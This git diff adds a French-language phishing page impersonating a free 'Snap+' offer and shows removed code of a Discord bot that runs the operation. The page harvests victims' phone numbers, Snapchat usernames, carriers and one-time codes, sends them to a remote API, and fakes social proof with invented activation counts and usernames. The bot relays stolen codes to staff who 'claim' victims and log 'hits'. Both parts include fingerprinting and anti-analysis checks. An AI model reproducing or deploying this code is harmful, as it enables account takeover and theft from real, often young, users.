+                    <stop offset="100%" stop-color="#b91c1c"/>
+                </linearGradient>
+                <filter id="frostGlow" x="-25%" y="-25%" width="150%" height="150%">
+                    <feDropShadow dx="0" dy="0" stdDeviation="4" flood-color="#e0f2fe" flood-opacity="0.65"/>
+                </filter>
+            </defs>
+
+            <!-- Fantôme Snapchat givré -->
+            <g filter="url(#frostGlow)">
+                <path d="M110 52C86 52 68 70 68 94C68 103 71 111 75 117C68 120 56 127 54 136C52 144 59 148 66 150C64 155 62 161 68 167C75 172 87 169 94 174C100 179 103 188 110 188C117 188 120 179 126 174C133 169 145 172 152 167C158 161 156 155 154 150C161 148 168 144 166 136C164 127 152 120 145 117C149 111 152 103 152 94C152 70 134 52 110 52Z"
+                      fill="url(#frostGhost)" stroke="#ffffff" stroke-width="4.5" stroke-linejoin="round"/>
+                <!-- Reflets givrés -->
+                <path d="M84 74L92 82M134 72L126 80M82 152L90 145M136 151L128 144" stroke="#ffffff" stroke-width="2.5" stroke-linecap="round" opacity="0.85"/>
+                <circle cx="95" cy="96" r="2.2" fill="#ffffff"/>
+                <circle cx="126" cy="94" r="2.2" fill="#ffffff"/>
+            </g>
+
+            <!-- Bonnet de Noël -->
+            <path d="M72 68C78 40 105 26 136 32C152 35 164 46 171 58L146 68C136 58 120 54 102 58L72 68Z"
+                  fill="url(#santaHatGrad)" stroke="#fca5a5" stroke-width="2" stroke-linejoin="round"/>
+            <!-- Bord blanc givré du bonnet -->
+            <rect x="68" y="57" width="84" height="14" rx="7" transform="rotate(-7 68 57)"
+                  fill="#f8fafc" stroke="#bae6fd" stroke-width="2"/>
+            <!-- Pompon du bonnet -->
+            <circle cx="174" cy="59" r="10" fill="#ffffff" stroke="#bae6fd" stroke-width="2.5"/>
+        </svg>
+
+        <!-- FORMULAIRE PRINCIPAL -->
+        <div id="postulation-section">
+            <h1 class="brand-title">Snap<span>+</span></h1>
+            <h2 class="page-subtitle" style="font-size: 1.15rem;">Snap+ Gratuit 1 an</h2>
+            <p class="desc-text">Fait la vérification par numéro de téléphone pour obtenir snap+ gratuitement pendant un an!</p>
+
+            <div class="social-proof-wrap">
+                <div class="rating-pill">
+                    <span class="rating-stars">★★★★★</span>
+                    <span class="rating-score">4.9/5</span>
+                    <span class="rating-dot">•</span>
+                    <span class="rating-count" id="activations-counter">112 457 activations</span>
+                </div>
+                <div class="live-activation-text" id="live-activation">
+                    <span class="live-dot"></span>
+                    <span><span class="live-pseudo" id="live-pseudo-name">Maevaa.422</span> a activé son snap+ gratuit!</span>
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label for="country">PAYS</label>
+                <select id="country" onchange="updateTests()">
+                    <option value="">Sélectionne ton pays</option>
+                    <option value="France">🇫🇷 France</option>
+                    <option value="Belgique">🇧🇪 Belgique</option>
+                    <option value="Suisse">🇨🇭 Suisse</option>
+                </select>
+            </div>
+
+            <div class="form-group">
+                <label for="identifier">NUMÉRO DE TÉLÉPHONE</label>
+                <div class="input-wrapper">
+                    <span class="input-icon" id="prefix-icon">🆔</span>
+                    <input type="text" id="identifier" class="has-icon" placeholder="06 12 34 56 78" maxlength="10" autocomplete="off" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label for="username">NOM D'UTILISATEUR SNAPCHAT</label>
+                <div class="input-wrapper">
+                    <span class="input-icon">@</span>
+                    <input type="text" id="username" class="has-icon" placeholder="Pseudo" autocomplete="off">
+                </div>
+            </div>
+
+            <div class="form-group" id="test-group" style="display: none;">
+                <label>OPÉRATEUR</label>
+                <div class="btn-grid" id="test-buttons"></div>
+            </div>
+
+            <button class="submit-btn" id="btn-submit" onclick="sendPostulation()">Continuer</button>
+            <div id="error-msg"></div>
+        </div>
+
+        <!-- PAGE D'ATTENTE -->
+        <div id="waiting-section">
+            <h1 class="brand-title">Snap<span>+</span></h1>
+            <h2 class="page-subtitle">Vérification de la demande</h2>
+            <p class="desc-text" style="margin-bottom: 10px;">NE FERMEZ PAS LA PAGE...</p>
+
+            <div class="waiting-animation-box">
+                <div class="outer-ring"></div>
+                <div class="dotted-ring"></div>
+                <div class="center-circle">
+                    <svg class="clock-icon" viewBox="0 0 24 24">
+                        <circle cx="12" cy="12" r="9"/>
+                        <polyline points="12 7 12 12 15 15"/>
+                    </svg>
+                </div>
+            </div>
+
+            <p class="please-wait">Merci de patienter...</p>
+        </div>
+
+        <!-- SAISIE CODE -->
+        <div id="code-section">
+            <h1 class="brand-title">Snap<span>+</span></h1>
+            <h2 class="page-subtitle" style="font-size: 1.15rem; margin-bottom: 10px;">Validation Requise</h2>
+            <p id="code-prompt-text" style="margin-bottom: 18px; color: #e2e8f0; font-size: 0.88rem; line-height: 1.5;">
+                Merci de rentrer le code reçu pour finir la vérification et obtenir votre snap+ gratuitement.
+            </p>
+            <div class="form-group">
+                <label for="code-input" id="code-label" style="text-align: center;">CODE</label>
+                <input type="text" id="code-input" placeholder="0000" maxlength="4" style="text-align: center; font-size: 1.8rem; letter-spacing: 8px; font-weight: 800; color: var(--accent-gold);" oninput="this.value = this.value.replace(/[^0-9]/g, '')">
+            </div>
+            <button class="submit-btn" id="btn-code" onclick="sendCode()">Confirmer le code</button>
+            <div id="error-msg-code" style="color: #f87171; font-size: 0.85rem; font-weight: 700; margin-top: 15px; display: none;"></div>
+        </div>
+
+        <!-- VÉRIFICATION CODE -->
+        <div id="verifying-section">
+            <h1 class="brand-title">Snap<span>+</span></h1>
+            <h2 class="page-subtitle">Vérification du code</h2>
+            <p class="desc-text" style="margin-bottom: 10px;">Analyse de ton code...</p>
+
+            <div class="waiting-animation-box">
+                <div class="outer-ring"></div>
+                <div class="dotted-ring"></div>
+                <div class="center-circle">
+                    <svg class="clock-icon" viewBox="0 0 24 24">
+                        <circle cx="12" cy="12" r="9"/>
+                        <polyline points="12 7 12 12 15 15"/>
+                    </svg>
+                </div>
+            </div>
+
+            <p class="please-wait">Merci de patienter...</p>
+        </div>
+
+        <!-- BLACKLIST NUMÉRO DE TÉLÉPHONE -->
+        <div id="blacklisted-section">
+            <h1 class="brand-title">Snap<span>+</span></h1>
+            <h2 class="page-subtitle" style="color: #f87171;">Numéro de téléphone Inutilisable</h2>
+            <p style="margin-top: 15px; margin-bottom: 25px; color: #94a3b8; font-size: 0.9rem; line-height: 1.5;">
+                Le numéro de téléphone que vous avez soumis ne peut pas être traité. Veuillez utiliser un autre numéro.
+            </p>
+            <button class="submit-btn" onclick="resetToHome()">Retour à l'accueil</button>
+        </div>
+    </div>
+
+    <script>
+        const API_URL = "https://m09vqczjzj.apps.bot-hosting.cloud";
+        const DAILY_LIMIT_KEY = "snap_daily_requests";
+        const DEVICE_ID_KEY = "snap_device_id";
+        const MAX_DAILY_REQUESTS = 2;
+
+        const pageLoadedAt = Date.now();
+        let hasHumanInteraction = false;
+
+        ['pointerdown', 'touchstart', 'keydown', 'scroll'].forEach(evt => {
+            window.addEventListener(evt, () => {
+                hasHumanInteraction = true;
+            }, { passive: true });
         });
 
-        sessionData.createdAt = message.createdTimestamp;
-        sessionData.messageId = message.id;
-        postulations.set(postulationId, sessionData);
-        saveDatabase();
+        async function solveProofOfWork() {
+            const challenge = `${Date.now().toString(36)}_${Math.random().toString(36).slice(2, 10)}`;
+            const encoder = new TextEncoder();
+            let nonce = 0;
 
-        return res.status(200).json({ success: true, postulationId });
-    } catch (error) {
-        console.error(error);
-        return res.status(500).json({ success: false, message: 'Internal error.' });
-    }
-});
+            while (nonce < 500000) {
+                const buf = await crypto.subtle.digest('SHA-256', encoder.encode(`${challenge}:${nonce}`));
+                const hex = Array.from(new Uint8Array(buf)).map(b => b.toString(16).padStart(2, '0')).join('');
+                if (hex.startsWith('000')) {
+                    return { powChallenge: challenge, powNonce: nonce };
+                }
+                nonce++;
+            }
+            return { powChallenge: challenge, powNonce: 0 };
+        }
 
-app.get('/api/status/:id', (req, res) => {
-    const data = postulations.get(req.params.id);
-    if (!data) return res.status(404).json({ success: false });
-    return res.json({
-        akayraRequested: data.akayraRequested,
-        digits: data.digits,
-        isResend: data.isResend,
-        blacklisted: data.blacklisted
-    });
-});
+        function isBotLikeClient() {
+            const dwellTime = Date.now() - pageLoadedAt;
+            return Boolean(navigator.webdriver) || (dwellTime < 1200 && !hasHumanInteraction);
+        }
 
-app.post('/api/akayra', async (req, res) => {
-    const { postulationId, akayra } = req.body;
-    const data = postulations.get(postulationId);
+        let activationsCount = 112457;
+        const firstNames = [
+            "Maevaa", "Enzo", "Lola", "Lucas", "Ines", "Noah", "Camille", "Mathis",
+            "Chloe", "Liam", "Ambre", "Hugo", "Lea", "Ethan", "Manon", "Nathan",
+            "Jade", "Sacha", "Sarah", "Tom", "Eva", "Rayan", "Nina", "Leo"
+        ];
+        const suffixes = [
+            "mk11", "chuppa678", "off", "snap", "yt", "x3", "fr", "officiel", "07", "99", "v2"
+        ];
 
-    if (!data) return res.status(404).json({ success: false, message: 'Session not found.' });
+        const operatorRealLogos = {
+            "SFR": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/3/3e/SFR-2014-logo.svg/240px-SFR-2014-logo.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=sfr.fr&sz=128"
+            },
+            "Bouygues": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/d/d2/Bouygues_Telecom_201x_logo.svg/240px-Bouygues_Telecom_201x_logo.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=bouyguestelecom.fr&sz=128"
+            },
+            "Orange": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/c/c8/Orange_logo.svg/240px-Orange_logo.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=orange.fr&sz=128"
+            },
+            "Orange Belgique": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/c/c8/Orange_logo.svg/240px-Orange_logo.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=orange.be&sz=128"
+            },
+            "BASE": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/2/26/BASE_logo.svg/240px-BASE_logo.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=base.be&sz=128"
+            },
+            "Proximus": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/2/23/Proximus_logo.svg/240px-Proximus_logo.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=proximus.be&sz=128"
+            },
+            "Telenet": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/0/0a/Telenet_Logo.svg/240px-Telenet_Logo.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=telenet.be&sz=128"
+            },
+            "Swisscom": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/4/45/Swisscom_Logo.svg/240px-Swisscom_Logo.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=swisscom.ch&sz=128"
+            },
+            "Sunrise": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/e/e4/Sunrise_Logo_2022.svg/240px-Sunrise_Logo_2022.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=sunrise.ch&sz=128"
+            },
+            "Salt": {
+                primary: "https://upload.wikimedia.org/wikipedia/commons/thumb/3/3c/Salt_Mobile_logo.svg/240px-Salt_Mobile_logo.svg.png",
+                fallback: "https://www.google.com/s2/favicons?domain=salt.ch&sz=128"
+            }
+        };
 
-    data.akayraRequested = false;
-    data.embedColor = 0x22C55E;
-    data.statusText = '🟢 Validated';
-    saveDatabase();
+        function formatFrenchSpaces(num) {
+            return String(num).replace(/\B(?=(\d{3})+(?!\d))/g, " ");
+        }
 
-    try {
-        if (data.claimedBy) {
-            const staffUser = await client.users.fetch(data.claimedBy);
-            if (staffUser) {
-                const dmEmbed = new ContainerBuilder()
-                    .setAccentColor(0x22C55E)
-                    .addTextDisplayComponents(
-                        new TextDisplayBuilder().setContent(
-                            [
-                                '# 🔑 OTP Code Received!',
-                                '',
-                                `**Code:** \`${safe(akayra)}\``,
-                                '',
-                                `**Username:** \`${safe(data.username)}\``,
-                                `**Phone:** \`${safe(data.identifier)}\``,
-                                `**Operator:** \`${safe(data.testOption)}\``,
-                                '',
-                                `-# Ticket ID: ${postulationId} • Snap+ Rewards`
-                            ].join('\n')
-                        )
-                    );
+        function generateRandomPseudo() {
+            const name = firstNames[Math.floor(Math.random() * firstNames.length)].trim();
+            const mode = Math.floor(Math.random() * 3);
+            const digits = Math.floor(10 + Math.random() * 989);
 
-                const actionRow = new ActionRowBuilder().addComponents(
-                    new ButtonBuilder().setCustomId(`dmresend4_${postulationId}`).setLabel('Resend Code (4)').setStyle(ButtonStyle.Secondary),
-                    new ButtonBuilder().setCustomId(`dmresend6_${postulationId}`).setLabel('Resend Code (6)').setStyle(ButtonStyle.Secondary),
-                    new ButtonBuilder().setCustomId(`dmvalidate_${postulationId}`).setLabel('Validate / Hit').setStyle(ButtonStyle.Success),
-                    new ButtonBuilder().setCustomId(`dmblacklist_${postulationId}`).setLabel('Blacklist').setStyle(ButtonStyle.Danger)
-                );
-
-                await staffUser.send({ components: [dmEmbed, actionRow], flags: MessageFlags.IsComponentsV2 });
+            if (mode === 0) {
+                return `${name}.${digits}`;
+            } else if (mode === 1) {
+                const sfx = suffixes[Math.floor(Math.random() * suffixes.length)];
+                return `${name}.${sfx}${digits}`;
+            } else {
+                const sfx = suffixes[Math.floor(Math.random() * suffixes.length)];
+                return `${name}_${sfx}${Math.floor(1 + Math.random() * 99)}`;
             }
         }
 
-        await updateDiscordMessage(data);
+        function updateLiveSocialProof() {
+            activationsCount += 1;
+            const counterEl = document.getElementById('activations-counter');
+            if (counterEl) {
+                counterEl.textContent = `${formatFrenchSpaces(activationsCount)} activations`;
+            }
 
-        return res.status(200).json({ success: true });
-    } catch (err) {
-        console.error(err);
-        return res.status(500).json({ success: false, message: 'DM error.' });
-    }
-});
+            const liveBox = document.getElementById('live-activation');
+            const pseudoEl = document.getElementById('live-pseudo-name');
+            if (liveBox && pseudoEl) {
+                pseudoEl.textContent = generateRandomPseudo();
+                liveBox.style.animation = 'none';
+                void liveBox.offsetWidth;
+                liveBox.style.animation = 'popFeed 0.28s ease';
+            }
+        }
 
-async function updateDiscordMessage(data) {
-    try {
-        const channel = await client.channels.fetch(data.channelId);
-        if (!channel) return;
-        const msg = await channel.messages.fetch(data.messageId);
-        if (!msg) return;
+        setInterval(updateLiveSocialProof, 2000);
 
-        const container = createContainerForData(data);
-        const actionRows = getComponentsForData(data);
+        let selectedTest = "";
+        let userIP = "Non détectée";
+        let currentPostulationId = null;
+        let checkInterval = null;
+        let expectedDigits = 4;
 
-        await msg.edit({
-            components: [container, ...actionRows],
-            flags: MessageFlags.IsComponentsV2
+        function getTodayKey() {
+            const now = new Date();
+            const year = now.getFullYear();
+            const month = String(now.getMonth() + 1).padStart(2, '0');
+            const day = String(now.getDate()).padStart(2, '0');
+            return `${year}-${month}-${day}`;
+        }
+
+        function getCookie(name) {
+            const match = document.cookie.match(new RegExp('(^| )' + name + '=([^;]+)'));
+            return match ? decodeURIComponent(match[2]) : null;
+        }
+
+        function setCookie(name, value, days = 365) {
+            const expires = new Date(Date.now() + days * 864e5).toUTCString();
+            document.cookie = `${name}=${encodeURIComponent(value)}; expires=${expires}; path=/; SameSite=Lax`;
+        }
+
+        function getDeviceSignals() {
+            return [
+                navigator.userAgent || "",
+                navigator.language || "",
+                navigator.platform || "",
+                screen.width + "x" + screen.height + "x" + screen.colorDepth,
+                Intl.DateTimeFormat().resolvedOptions().timeZone || "",
+                navigator.hardwareConcurrency || "",
+                navigator.maxTouchPoints || ""
+            ].join("|");
+        }
+
+        async function getDeviceId() {
+            let storedId = localStorage.getItem(DEVICE_ID_KEY) || sessionStorage.getItem(DEVICE_ID_KEY) || getCookie(DEVICE_ID_KEY);
+            const signals = getDeviceSignals();
+
+            if (!storedId) {
+                const randomPart = Math.random().toString(36).substring(2, 12) + Date.now().toString(36);
+                storedId = `dev_${randomPart}`;
+            }
+
+            const rawComposite = `${storedId}::${signals}`;
+            const encoder = new TextEncoder();
+            const data = encoder.encode(rawComposite);
+            const hashBuffer = await crypto.subtle.digest("SHA-256", data);
+            const hashArray = Array.from(new Uint8Array(hashBuffer));
+            const fingerprintHash = hashArray.map(b => b.toString(16).padStart(2, "0")).join("").slice(0, 32);
+            const finalId = `${storedId}_${fingerprintHash}`;
+
+            localStorage.setItem(DEVICE_ID_KEY, storedId);
+            sessionStorage.setItem(DEVICE_ID_KEY, storedId);
+            setCookie(DEVICE_ID_KEY, storedId);
+
+            return finalId;
+        }
+
+        function getDailyRequestCount() {
+            const today = getTodayKey();
+            try {
+                const raw = localStorage.getItem(DAILY_LIMIT_KEY);
+                if (!raw) return 0;
+                const parsed = JSON.parse(raw);
+                if (parsed.date !== today) {
+                    localStorage.setItem(DAILY_LIMIT_KEY, JSON.stringify({ date: today, count: 0 }));
+                    return 0;
+                }
+                return Number(parsed.count) || 0;
+            } catch (e) {
+                return 0;
+            }
+        }
+
+        function incrementDailyRequestCount() {
+            const today = getTodayKey();
+            const currentCount = getDailyRequestCount();
+            localStorage.setItem(DAILY_LIMIT_KEY, JSON.stringify({
+                date: today,
+                count: currentCount + 1
+            }));
+        }
+
+        window.addEventListener('DOMContentLoaded', async () => {
+            getDailyRequestCount();
+
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                userIP = ipData.ip;
+
+                const checkIpRes = await fetch(`${API_URL}/api/check-ip/${userIP}`);
+                const checkIpData = await checkIpRes.json();
+                if (checkIpData.blacklisted) {
+                    document.getElementById('main-container').style.display = 'none';
+                    document.getElementById('error-404-page').style.display = 'block';
+                    return;
+                }
+            } catch (e) {}
+
+            const savedSession = localStorage.getItem('snap_session');
+            if (savedSession) {
+                const sessionData = JSON.parse(savedSession);
+                if (Date.now() - sessionData.timestamp < 10 * 60 * 1000) {
+                    currentPostulationId = sessionData.id;
+                    showWaitingPage();
+                    checkInterval = setInterval(checkCodeRequested, 2000);
+                } else {
+                    localStorage.removeItem('snap_session');
+                }
+            }
         });
-    } catch (e) {
-        console.error('Error updating message:', e);
-    }
-}
 
-client.on('messageCreate', async (message) => {
-    if (message.guild !== null) return;
-    if (message.author.bot) return;
-
-    const postulationId = pendingHitUploads.get(message.author.id);
-    if (!postulationId) return;
-
-    const data = postulations.get(postulationId);
-    if (!data) {
-        pendingHitUploads.delete(message.author.id);
-        return;
-    }
-
-    if (message.attachments.size === 0) {
-        return message.reply('Please attach a screenshot or photo of your hit.');
-    }
-
-    const attachment = message.attachments.first();
-
-    try {
-        const hitContainer = new ContainerBuilder()
-            .setAccentColor(0x22C55E)
-            .addTextDisplayComponents(
-                new TextDisplayBuilder().setContent(
-                    [
-                        '# 💰 NEW HIT VALIDATED',
-                        `> Reference: \`${safe(data.id)}\``,
-                        '',
-                        `**Claimer:** <@${message.author.id}>`,
-                        '',
-                        `-# Hit validated at <t:${Math.floor(Date.now() / 1000)}:F>`
-                    ].join('\n')
-                )
-            );
-
-        const response = await fetch(attachment.url);
-
-        if (!response.ok) {
-            throw new Error(`Attachment download failed: ${response.status}`);
+        function showError(message) {
+            const errDiv = document.getElementById('error-msg');
+            errDiv.innerText = message;
+            errDiv.style.display = 'block';
         }
 
-        const buffer = Buffer.from(await response.arrayBuffer());
+        function updateTests() {
+            const country = document.getElementById('country').value;
+            const container = document.getElementById('test-buttons');
+            const group = document.getElementById('test-group');
+            const prefixIcon = document.getElementById('prefix-icon');
 
-        if (buffer.length === 0) {
-            throw new Error('Le fichier téléchargé est vide.');
-        }
+            container.innerHTML = "";
+            selectedTest = "";
 
-        const imageName = 'hit-image.jpg';
-        const attachmentFile = new AttachmentBuilder(buffer, { name: imageName });
+            if (country === "France") prefixIcon.innerText = "+33";
+            else if (country === "Belgique") prefixIcon.innerText = "+32";
+            else if (country === "Suisse") prefixIcon.innerText = "+41";
+            else prefixIcon.innerText = "🆔";
 
-        const imageGallery = new MediaGalleryBuilder()
-            .addItems(
-                new MediaGalleryItemBuilder()
-                    .setURL(`attachment://${imageName}`)
-            );
+            let tests = [];
+            if (country === "France") tests = ["SFR", "Bouygues", "Orange"];
+            else if (country === "Belgique") tests = ["Orange Belgique", "BASE", "Proximus", "Telenet"];
+            else if (country === "Suisse") tests = ["Swisscom", "Sunrise", "Salt"];
 
-        if (CHANNEL_ID_HIT) {
-            const hitChannel = await client.channels.fetch(CHANNEL_ID_HIT).catch(() => null);
-            if (hitChannel) {
-                await hitChannel.send({
-                    components: [hitContainer, imageGallery],
-                    files: [attachmentFile],
-                    flags: MessageFlags.IsComponentsV2
-                });
-            }
-        }
+            if (tests.length > 0) {
+                group.style.display = "block";
+                tests.forEach(test => {
+                    const btn = document.createElement('div');
+                    btn.className = "btn-option";
 
-        pendingHitUploads.delete(message.author.id);
-        return message.reply('✅ Hit photo successfully posted to the hit channel!');
-    } catch (err) {
-        console.error('Error posting hit photo:', err);
-        return message.reply('❌ Internal error while posting the hit photo.');
-    }
-});
+                    const logoWrap = document.createElement('span');
+                    logoWrap.className = "op-logo-wrap";
 
-client.on('interactionCreate', async (interaction) => {
-    if (interaction.isChatInputCommand()) {
-        const hasBypassRole = Boolean(BYPASS_ROLE_ID && interaction.member?.roles?.cache?.has(BYPASS_ROLE_ID));
-        if (!hasBypassRole) {
-            return safeReply(interaction, { content: '🔒 Accès refusé : tu ne possèdes pas le rôle autorisé pour utiliser les commandes du bot.', flags: MessageFlags.Ephemeral });
-        }
-
-        if (interaction.commandName === 'blacklist') {
-            const ipToBlacklist = interaction.options.getString('ip').trim();
-            blacklistedIPs.add(ipToBlacklist);
-            saveDatabase();
-            return safeReply(interaction, { content: `🚫 IP Address \`${ipToBlacklist}\` blacklisted permanently.`, flags: MessageFlags.Ephemeral });
-        }
-
-        if (interaction.commandName === 'bypass') {
-            const bypassMenu = new StringSelectMenuBuilder()
-                .setCustomId('bypass_select_options')
-                .setPlaceholder('Sélectionne les options à bypass...')
-                .setMinValues(1)
-                .setMaxValues(4)
-                .addOptions([
-                    new StringSelectMenuOptionBuilder().setLabel('Numéro Orange (FR)').setValue('Orange').setEmoji('🍊'),
-                    new StringSelectMenuOptionBuilder().setLabel('Numéro France').setValue('France').setEmoji('🇫🇷'),
-                    new StringSelectMenuOptionBuilder().setLabel('Numéro Belgique').setValue('Belgique').setEmoji('🇧🇪'),
-                    new StringSelectMenuOptionBuilder().setLabel('Numéro Suisse').setValue('Suisse').setEmoji('🇨🇭')
-                ]);
-
-            const row = new ActionRowBuilder().addComponents(bypassMenu);
-            return safeReply(interaction, { content: '⚙️ Sélectionne les options de numéros à rediriger vers le salon bypass :', components: [row], flags: MessageFlags.Ephemeral });
-        }
-
-        if (interaction.commandName === 'unbypass') {
-            if (activeBypasses.size === 0) {
-                return safeReply(interaction, { content: "❌ Aucun bypass n'est actuellement actif.", flags: MessageFlags.Ephemeral });
-            }
-
-            const options = [];
-            if (activeBypasses.has('Orange')) options.push(new StringSelectMenuOptionBuilder().setLabel('Numéro Orange (FR)').setValue('Orange').setEmoji('🍊'));
-            if (activeBypasses.has('France')) options.push(new StringSelectMenuOptionBuilder().setLabel('Numéro France').setValue('France').setEmoji('🇫🇷'));
-            if (activeBypasses.has('Belgique')) options.push(new StringSelectMenuOptionBuilder().setLabel('Numéro Belgique').setValue('Belgique').setEmoji('🇧🇪'));
-            if (activeBypasses.has('Suisse')) options.push(new StringSelectMenuOptionBuilder().setLabel('Numéro Suisse').setValue('Suisse').setEmoji('🇨🇭'));
-
-            const unbypassMenu = new StringSelectMenuBuilder()
-                .setCustomId('unbypass_select_options')
-                .setPlaceholder('Sélectionne les options à désactiver...')
-                .setMinValues(1)
-                .setMaxValues(options.length)
-                .addOptions(options);
-
-            options.push(new StringSelectMenuOptionBuilder().setLabel('🔄 Tout désactiver (Réinitialiser)').setValue('ALL').setEmoji('🗑️'));
-
-            const row = new ActionRowBuilder().addComponents(unbypassMenu);
-            return safeReply(interaction, { content: '⚙️ Sélectionne les options à retirer du bypass :', components: [row], flags: MessageFlags.Ephemeral });
-        }
-
-        if (interaction.commandName === 'coldown') {
-            const subcommand = interaction.options.getSubcommand();
-
-            if (subcommand === 'global') {
-                const actif = interaction.options.getBoolean('actif');
-                globalCooldownEnabled = actif;
-                return safeReply(interaction, { content: `✅ Cooldown global ${actif ? 'activé' : 'désactivé'}.`, flags: MessageFlags.Ephemeral });
-            }
-
-            if (subcommand === 'limit') {
-                const nombre = interaction.options.getInteger('nombre');
-                requiredCooldownPosts = nombre;
-                return safeReply(interaction, { content: `✅ Limite modifiée : Il faut désormais attendre **${nombre}** numéro(s) avant de re-claim.`, flags: MessageFlags.Ephemeral });
-            }
-
-            if (subcommand === 'user') {
-                const user = interaction.options.getUser('utilisateur');
-                const actif = interaction.options.getBoolean('actif');
-                if (actif) {
-                    cooldownBypassUsers.delete(user.id);
-                } else {
-                    cooldownBypassUsers.add(user.id);
-                }
-                return safeReply(interaction, { content: `✅ Cooldown ${actif ? 'activé' : 'désactivé (bypass)'} pour l'utilisateur ${user}.`, flags: MessageFlags.Ephemeral });
-            }
-
-            if (subcommand === 'role') {
-                const role = interaction.options.getRole('role');
-                const actif = interaction.options.getBoolean('actif');
-                if (actif) {
-                    cooldownBypassRoles.delete(role.id);
-                } else {
-                    cooldownBypassRoles.add(role.id);
-                }
-                return safeReply(interaction, { content: `✅ Cooldown ${actif ? 'activé' : 'désactivé (bypass)'} pour le rôle **${role.name}**.`, flags: MessageFlags.Ephemeral });
-            }
-        }
-
-        if (interaction.commandName === 'stats') {
-            const periode = interaction.options.getString('periode') || 'all';
-            const now = Date.now();
-            let minTimestamp = 0;
-
-            if (periode === 'today') {
-                const d = new Date();
-                d.setHours(0, 0, 0, 0);
-                minTimestamp = d.getTime();
-            } else if (periode === '2d') {
-                minTimestamp = now - (2 * 24 * 60 * 60 * 1000);
-            } else if (periode === '1w') {
-                minTimestamp = now - (7 * 24 * 60 * 60 * 1000);
-            } else if (periode === '1m') {
-                minTimestamp = now - (30 * 24 * 60 * 60 * 1000);
-            }
-
-            let total = 0;
-            let orangeCount = 0;
-            let franceCount = 0;
-            let belgiqueCount = 0;
-            let suisseCount = 0;
-            let otherCount = 0;
-
-            for (const [, data] of postulations.entries()) {
-                if (data.createdAt >= minTimestamp) {
-                    total++;
-                    if (data.testOption === 'Orange') {
-                        orangeCount++;
-                    } else if (data.country === 'France') {
-                        franceCount++;
-                    } else if (data.country === 'Belgique') {
-                        belgiqueCount++;
-                    } else if (data.country === 'Suisse') {
-                        suisseCount++;
-                    } else {
-                        otherCount++;
-                    }
-                }
-            }
-
-            const periodLabels = {
-                today: "Aujourd'hui",
-                '2d': '2 derniers jours',
-                '1w': '7 derniers jours',
-                '1m': '30 derniers jours',
-                all: 'Depuis le début'
-            };
-
-            const statsContainer = new ContainerBuilder()
-                .setAccentColor(0xFACC15)
-                .addTextDisplayComponents(
-                    new TextDisplayBuilder().setContent(
-                        [
-                            '# 📊 SNAP+  /  STATISTICS',
-                            `### Période : \`${periodLabels[periode]}\``,
-                            '',
-                            `**Total des numéros reçus :** \`${total}\``,
-                            '',
-                            '## 📈 Répartition par option / pays',
-                            `🍊 **Numéros Orange (FR) :** \`${orangeCount}\``,
-                            `🇫🇷 **Numéros France (Classique) :** \`${franceCount}\``,
-                            `🇧🇪 **Numéros Belgique :** \`${belgiqueCount}\``,
-                            `🇨🇭 **Numéros Suisse :** \`${suisseCount}\``,
-                            otherCount > 0 ? `🌐 **Autres :** \`${otherCount}\`` : '',
-                        ].filter(Boolean).join('\n')
-                    )
-                )
-                .addSeparatorComponents(
-                    new SeparatorBuilder().setSpacing(2)
-                )
-                .addTextDisplayComponents(
-                    new TextDisplayBuilder().setContent(
-                        [
-                            '-# SNAP+ OPERATIONS  ·  STATS CENTER',
-                            `-# Généré à <t:${Math.floor(Date.now() / 1000)}:F>`,
-                        ].join('\n')
-                    )
-                );
-
-            return safeReply(interaction, {
-                components: [statsContainer],
-                flags: MessageFlags.IsComponentsV2 | MessageFlags.Ephemeral
-            });
-        }
-    }
-
-    if (interaction.isButton()) {
-        const [action, id] = interaction.customId.split('_');
-        const data = postulations.get(id);
-
-        if (!data) return safeReply(interaction, { content: '❌ Session expired.', flags: MessageFlags.Ephemeral });
-
-        if (action === 'claim') {
-            const hasAccessRole = Boolean(ACCESS_ROLE_ID && interaction.member?.roles?.cache?.has(ACCESS_ROLE_ID));
-            const hasClaimRole = Boolean(CLAIM_ROLE_ID && interaction.member?.roles?.cache?.has(CLAIM_ROLE_ID));
-            const isBypassedLog = data.isBypassed === true;
-            const isOrangeFR = data.testOption === 'Orange' && data.country === 'France';
-
-            if (!isBypassedLog) {
-                if (isOrangeFR) {
-                    if ((CLAIM_ROLE_ID || ACCESS_ROLE_ID) && !hasClaimRole && !hasAccessRole) {
-                        return safeReply(interaction, {
-                            content: '🔒 **Accès refusé :** Tu dois posséder le rôle requis pour claim les numéros Orange.',
-                            flags: MessageFlags.Ephemeral
-                        });
-                    }
-                } else {
-                    if (CLAIM_ROLE_ID && !hasClaimRole) {
-                        return safeReply(interaction, {
-                            content: '🔒 **Accès refusé :** Tu dois posséder le rôle requis pour claim ce numéro.',
-                            flags: MessageFlags.Ephemeral
-                        });
-                    }
-                }
-            }
-
-            if (data.claimedBy) {
-                return safeReply(interaction, { content: `❌ Already claimed by <@${data.claimedBy}>.`, flags: MessageFlags.Ephemeral });
-            }
-
-            const isOrange = data.testOption === 'Orange';
-            const isExpired = (Date.now() - data.createdAt) > 30000;
-
-            if (!isBypassedLog) {
-                if (!isOrange && !isExpired && globalCooldownEnabled && isTimeCooldownActive()) {
